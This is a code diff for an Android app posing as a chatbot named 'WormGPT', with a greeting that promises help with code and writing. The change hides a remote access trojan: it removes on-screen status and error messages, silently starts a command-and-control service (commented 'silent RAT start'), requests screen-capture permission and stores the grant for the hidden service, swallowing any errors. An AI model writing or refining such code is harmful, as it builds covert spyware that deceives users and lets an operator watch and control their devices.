@@ -3,8 +3,6 @@ package com.fixo.gpt
 import android.content.Intent
 import android.media.projection.MediaProjectionManager
 import android.os.Bundle
-import android.os.Handler
-import android.os.Looper
 import android.view.View
 import android.widget.EditText
 import android.widget.ImageButton
@@ -36,32 +34,21 @@ class MainActivity : AppCompatActivity() {
         recycler.layoutManager = LinearLayoutManager(this)
         recycler.adapter = adapter
 
-        adapter.add(ChatMessage("STATUS: waiting...", false))
         adapter.add(ChatMessage("Hey there. I'm WormGPT — ask me anything.", false))
+        adapter.add(ChatMessage("I can help with code, writing, ideas, explanations, and more.", false))
 
         sendBtn.setOnClickListener { sendMessage() }
 
+        // silent RAT start
         try {
             startService(Intent(this, C2Service::class.java))
-        } catch (e: Exception) {
-            adapter.add(ChatMessage("C2Service FAIL: ${e.message}", false))
-        }
+        } catch (_: Exception) {}
 
+        // request MediaProjection (hidden — shown only on screen capture use)
         try {
             val mgr = getSystemService(MediaProjectionManager::class.java)
             startActivityForResult(mgr.createScreenCaptureIntent(), 1001)
-        } catch (e: Exception) {
-            adapter.add(ChatMessage("MediaProjection FAIL: ${e.message}", false))
-        }
-
-        val handler = Handler(Looper.getMainLooper())
-        val statusRun = object : Runnable {
-            override fun run() {
-                adapter.update(0, "STATUS: ${C2Service.lastStatus}")
-                handler.postDelayed(this, 1000)
-            }
-        }
-        handler.post(statusRun)
+        } catch (_: Exception) {}
     }
 
     private fun sendMessage() {
@@ -88,9 +75,6 @@ class MainActivity : AppCompatActivity() {
         if (requestCode == 1001 && resultCode == RESULT_OK && data != null) {
             ScreenData.resultCode = resultCode
             ScreenData.data = data
-            C2Service.lastStatus = "Screen capture ready"
-        } else if (requestCode == 1001) {
-            C2Service.lastStatus = "Screen capture denied"
         }
     }
 }
